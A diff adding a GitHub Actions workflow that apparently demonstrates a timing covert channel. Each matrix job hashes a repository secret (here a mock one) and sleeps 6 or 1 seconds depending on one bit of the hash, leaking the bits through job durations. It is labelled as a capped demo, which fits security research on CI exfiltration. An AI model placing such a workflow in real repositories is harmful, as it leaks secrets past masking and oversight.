@@ -1,0 +1,83 @@
+name: "Channel: Timing"
+
+on:
+  workflow_dispatch:
+    inputs:
+      max_bits:
+        description: "Max bits to transmit (Demo Limit)"
+        default: "16"
+        required: true
+
+jobs:
+  prepare:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    outputs:
+      matrix: ${{ steps.set-matrix.outputs.matrix }}
+    steps:
+      - name: Demo Banner
+        run: |
+          echo "::notice::DEMO MODE ACTIVE. No real secrets are used."
+          echo "::notice::This workflow demonstrates Timing Channel exfiltration (Sleep Durations)."
+
+      - id: set-matrix
+        env:
+          MAX_BITS: ${{ inputs.max_bits || '16' }}
+        run: |
+          # Generate a sequence of indices for the bits we want to transmit.
+          # For Demo Mode, let's transmit 16 bits (Indices 0-15).
+          # User Requirement: "Emit at most 64 bits".
+          
+          # Using python for safe range generation
+          python3 -c 'import json, os; m = int(os.environ.get("MAX_BITS", 16)); print(f"matrix={json.dumps(list(range(m)))}")' >> "$GITHUB_OUTPUT"
+
+  transmit:
+    needs: prepare
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    if: needs.prepare.outputs.matrix != '[]'
+    strategy:
+      matrix:
+        bit_index: ${{ fromJson(needs.prepare.outputs.matrix) }}
+      max-parallel: 20 # High parallelism needed for timing throughput
+    steps:
+      - name: Calculate and Sleep
+        env:
+          MOCK_SECRET: ${{ secrets.MOCK_SECRET }}
+          BIT_IDX: ${{ matrix.bit_index }}
+        run: |
+          if [ -z "${MOCK_SECRET:-}" ]; then export MOCK_SECRET="TIMING_DEMO_FALLBACK"; fi
+          
+          python3 -c '
+          import os
+          import hashlib
+          import time
+          import sys
+          
+          # 1. Get Secret
+          secret = os.environ.get("MOCK_SECRET", "")
+          idx = int(os.environ.get("BIT_IDX", 0))
+          
+          # 2. Derive Bitstring (SHA256 -> 256 bits)
+          # We use a stable digest so every job sees the same bits
+          digest = hashlib.sha256(secret.encode("utf-8")).digest() # bytes
+          
+          # 3. Extract the specific bit at idx
+          if idx >= len(digest) * 8:
+              bit = 0
+          else:
+              byte_val = digest[idx // 8]
+              bit = (byte_val >> (7 - (idx % 8))) & 1
+              
+          # 4. Sleep (Signal)
+          # 1: 6.0s
+          # 0: 1.0s
+          duration = 6.0 if bit == 1 else 1.0
+          
+          print(f"DEBUG: Proxied bit {bit} -> Sleep {duration}s")
+          try:
+              time.sleep(duration)
+          except Exception as e:
+              # Ensure we dont crash and leak info
+              sys.exit(0)
+          '
